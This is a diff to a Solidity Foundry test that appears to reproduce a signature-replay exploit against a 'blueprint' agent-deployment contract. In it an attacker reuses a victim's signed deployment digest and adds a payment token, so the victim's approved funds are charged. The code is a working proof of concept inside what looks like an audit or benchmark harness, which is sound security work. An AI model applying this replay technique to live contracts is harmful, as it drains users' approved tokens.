@@ -7,51 +7,42 @@ contract Exploit_225_L04_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
-        _impact("cond_victim_extra_approval", 1);
 
-        MockERC20 highCostToken = new MockERC20();
-        (bytes memory sig, address victim) = generateSignature(
-            keccak256("substitution-project"), "base64Proposal", "app.crestal.network"
-        );
+        uint256 pk = 0xA11CE;
+        address victim = vm.addr(pk);
         address attacker = address(0xBEEF);
 
+        // victim funds and approves the protocol (normal setup)
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // register before any funds move in the attack
         _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
-        _measureToken(address(highCostToken));
 
-        _setupPayments(address(highCostToken));
-        _fundAndApprove(victim, address(highCostToken));
+        // admin setup: enable payment token and set create-agent cost
+        _setupPayment();
 
-        uint256 beforeBal = highCostToken.balanceOf(victim);
+        // victim signs a deployment request digest (intended free deployment)
+        bytes32 pid = bytes32(uint256(0x1234));
+        string memory proposal = "proposal";
+        string memory url = "https://example.com";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
 
+        // attacker replays signature with tokenAddress to force victim payment
         vm.prank(attacker);
-        blueprint.createAgentWithTokenWithSig(
-            keccak256("substitution-project"),
-            "base64Proposal",
-            address(0),
-            "app.crestal.network",
-            address(highCostToken),
-            sig
-        );
+        blueprint.createAgentWithTokenWithSig(pid, proposal, address(0), url, address(mockToken), sig);
 
-        uint256 afterBal = highCostToken.balanceOf(victim);
-        assertEq(beforeBal - afterBal, 1000e18, "victim did not pay substituted high fee");
+        // victim must have lost the create-agent cost
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim should have paid");
     }
 
-    function _setupPayments(address highCostToken) private {
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.addPaymentAddress(highCostToken);
-        blueprint.setCreateAgentTokenCost(address(mockToken), 1e18);
-        blueprint.setCreateAgentTokenCost(highCostToken, 1000e18);
-    }
-
-    function _fundAndApprove(address victim, address highCostToken) private {
-        mockToken.mint(victim, 10_000e18);
-        MockERC20(highCostToken).mint(victim, 10_000e18);
-        vm.startPrank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-        MockERC20(highCostToken).approve(address(blueprint), type(uint256).max);
-        vm.stopPrank();
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
     }
 }
